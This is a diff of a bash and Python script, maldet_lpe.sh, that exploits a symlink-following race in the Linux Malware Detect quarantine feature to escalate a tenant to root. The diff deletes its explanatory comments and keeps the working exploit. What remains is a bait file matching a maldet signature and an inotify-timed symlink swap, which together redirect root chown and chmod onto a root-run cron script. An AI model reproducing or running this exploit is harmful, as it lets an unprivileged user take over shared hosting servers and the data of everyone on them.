@@ -1,20 +1,6 @@
 #!/bin/bash
 #
-#  Linux Malware Detect (maldet / LMD)  tenant -> root  LPE
-#  Verified against CLEAN upstream v2.0.1 (github.com/rfxn/linux-malware-detect).
-#
-#  ROOT CAUSE (CWE-59 link-following + CWE-367 TOCTOU)
-#  maldet scans tenant files as root. With quarantine enabled (quarantine_hits=1,
-#  the standard cPanel/Imunify setting), lmd_quarantine.sh does path-based
-#  chmod()/chown() on the moved item and FOLLOWS SYMLINKS:
-#     quarantine: mv "$file" $quardir/x.rnd ; chmod 000 ; chown root:root
-#     restore:    chown $file_owner:$file_group ; chmod $file_mode ; mv back
-#  owner/group/mode come from the .info written from OUR original file. Win the
-#  race so a *symlink* lands in the quarantine dir -> those chmod/chown hit the
-#  symlink TARGET. On restore the target is chowned to US + chmod'd to 0777.
-#  Point it at a root-run cron script => root.
-#
-#  Entirely unprivileged. Usage (as tenant):  ./maldet_lpe.sh [TARGET-root-cron-script]
+# ./maldet_lpe.sh [target-root-cron-script]
 #
 set -u
 ME=$(id -un); MU=$(id -u)
@@ -36,29 +22,16 @@ fi
 
 SDIR="$H/public_html"; [ -d "$SDIR" ] && [ -w "$SDIR" ] || SDIR="$H"
 BAIT="$SDIR/.lmd_$$.php"
-# bait = literal php.inject.n1zb signature, which is also a maldet clean/ rule.
-# Matching a clean rule means a scan with quarantine_clean=1 AUTO restores (no
-# operator) = FULLY STANDALONE. With clean=0 it still detects and is operator-
-# restorable. v2.x hex engine works. (decodes to:  <?php $O00OO0='n1zb )
 N1ZB_HEX='3c3f70687020244f30304f4f303d276e317a62'
 WATCH="$H/.lmdwatch.$$.py"
 BK="$H/.lmd_tgt.$$.bak"
-# snapshot the ORIGINAL target now, before any scan - the auto clean rule may
-# touch the target through the symlink, so we must restore from this, not later.
 cp -f "$TARGET" "$BK" 2>/dev/null
-
 cat > "$WATCH" <<'PY'
-# Adaptive race watcher for LMD v2.x. The scan reads the hit file for DETECTION
-# (close #1), then STAT-GATHER writes the .info owner/mode (close #2, sometimes a
-# 3rd), then quarantine mv's it ~20-40ms later. We must swap the file for a symlink
-# AFTER the stat-gather burst (so .info keeps our user1:0777) but BEFORE the mv.
-# The burst is 1 or 2 closes, so: arm after close #2, then swap the instant the
-# burst goes quiet (~12ms) - lands in the pre-mv window whether it's 2 or 3 closes.
 import os,sys,ctypes,struct,select,time
 bait,target=sys.argv[1],sys.argv[2]
 SETTLE=0.012
 libc=ctypes.CDLL(None); fd=libc.inotify_init()
-libc.inotify_add_watch(fd,os.path.dirname(bait).encode(),0x8|0x10|0x40|0x200) # closes|MOVED_FROM|DELETE
+libc.inotify_add_watch(fd,os.path.dirname(bait).encode(),0x8|0x10|0x40|0x200)
 name=os.path.basename(bait).encode()
 closes=0; armed=False; t0=time.time()
 def do_swap():
@@ -69,7 +42,7 @@ def do_swap():
 while time.time()-t0 < 3600:
     r,_,_=select.select([fd],[],[], SETTLE if armed else 5.0)
     if not r:
-        if armed:                 # burst settled -> swap in the pre-mv window
+        if armed:                
             do_swap(); sys.exit(0)
         continue
     buf=os.read(fd,4096); i=0
@@ -77,7 +50,7 @@ while time.time()-t0 < 3600:
         _wd,mask,_c,length=struct.unpack_from('iIII',buf,i); i+=16
         nm=buf[i:i+length].split(b'\x00',1)[0]; i+=length
         if nm!=name: continue
-        if mask&(0x40|0x200):     # moved/deleted before we swapped = lost this round
+        if mask&(0x40|0x200):    
             sys.exit(0)
         if mask&(0x8|0x10):
             closes+=1
